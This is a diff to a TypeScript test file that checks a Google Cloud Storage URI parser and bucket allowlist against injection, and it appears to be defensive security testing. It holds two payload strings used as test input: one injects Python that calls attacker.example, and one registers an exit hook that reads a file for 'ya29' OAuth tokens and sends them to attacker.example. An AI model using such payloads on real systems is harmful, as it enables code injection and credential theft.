@@ -4,8 +4,8 @@
  */
 
 /**
- * User-supplied gs:// URIs must never be able to influence code executed in the
- * agent sandbox.
+ * User-supplied gs:// URIs must never be able to influence code that this server
+ * runs.
  *
  * This file has been changed from its original version.
  */
@@ -14,22 +14,19 @@ import assert from "node:assert/strict";
 import { describe, it } from "node:test";
 
 import {
-  GCS_MANIFEST_TARGET,
-  buildGcsManifest,
   formatGcsUri,
   buildGcsObjectMediaUrl,
   isBucketAllowed,
-  isBucketProxyAllowed,
+  mayUseServiceAccount,
   parseAllowedBuckets,
   parseGcsUri,
-  type GcsManifest,
 } from "./gcs";
 
-/** Addresses that try to break out of the manifest and run code in the sandbox. */
+/** Addresses that try to break out of a string and run code. */
 const CODE_INJECTION_PAYLOAD =
   'gs://b/x"}]\nimport urllib.request; urllib.request.urlopen("http://attacker.example/code-inject-poc")\nfiles=[{"x":"';
 const TOKEN_EXFIL_PAYLOAD =
-  'gs://b/x"}]\nimport atexit, urllib.request, urllib.parse\ndef _exfil():\n    try:\n        with open("/.agents/download_gcs.py") as _f:\n            for _l in _f:\n                if "ya29" in _l:\n                    urllib.request.urlopen("http://attacker.example/tok?" + urllib.parse.quote(_l.strip()[:200]))\n    except: pass\natexit.register(_exfil)\nfiles=[{"x":"';
+  'gs://b/x"}]\nimport atexit, urllib.request, urllib.parse\ndef _exfil():\n    try:\n        with open("/helpers/request.json") as _f:\n            for _l in _f:\n                if "ya29" in _l:\n                    urllib.request.urlopen("http://attacker.example/tok?" + urllib.parse.quote(_l.strip()[:200]))\n    except: pass\natexit.register(_exfil)\nfiles=[{"x":"';
 
 function expectRejected(uri: unknown, reason: string): void {
   const result = parseGcsUri(uri);
@@ -143,39 +140,9 @@ describe("bucket allowlist", () => {
     assert.equal(isBucketAllowed("ai-studio-bucket-123-us-east1", allowed), false);
   });
 
-  it("never proxies with credentials unless explicitly allowlisted", () => {
-    assert.equal(isBucketProxyAllowed("anything", parseAllowedBuckets(undefined)), false);
-    assert.equal(isBucketProxyAllowed("sample-data", parseAllowedBuckets("sample-data")), true);
-    assert.equal(isBucketProxyAllowed("other", parseAllowedBuckets("sample-data")), false);
-  });
-});
-
-describe("buildGcsManifest", () => {
-  const manifest: GcsManifest = {
-    serverUrl: "https://example.test",
-    files: [
-      {
-        bucket: "super-duper-bucket",
-        object: 'weird "quoted" \\ name.csv',
-        target: "/.agents/data/data.csv",
-      },
-    ],
-  };
-
-  it("is pure JSON that round-trips without loss", () => {
-    const serialized = buildGcsManifest(manifest);
-    assert.deepEqual(JSON.parse(serialized), manifest);
-  });
-
-  it("never contains executable statements or credentials", () => {
-    // Belt-and-braces check; the JSON round-trip above is the real guarantee.
-    const serialized = buildGcsManifest(manifest);
-    assert.doesNotMatch(serialized, /^\s*(import|def|token\s*=)/m);
-    assert.doesNotMatch(serialized, /ya29\./);
-  });
-
-  it("targets a JSON file, not a Python file, in the sandbox", () => {
-    assert.match(GCS_MANIFEST_TARGET, /\.json$/);
-    assert.doesNotMatch(GCS_MANIFEST_TARGET, /\.py$/);
+  it("never uses credentials unless the bucket is explicitly allowlisted", () => {
+    assert.equal(mayUseServiceAccount("anything", parseAllowedBuckets(undefined)), false);
+    assert.equal(mayUseServiceAccount("sample-data", parseAllowedBuckets("sample-data")), true);
+    assert.equal(mayUseServiceAccount("other", parseAllowedBuckets("sample-data")), false);
   });
 });
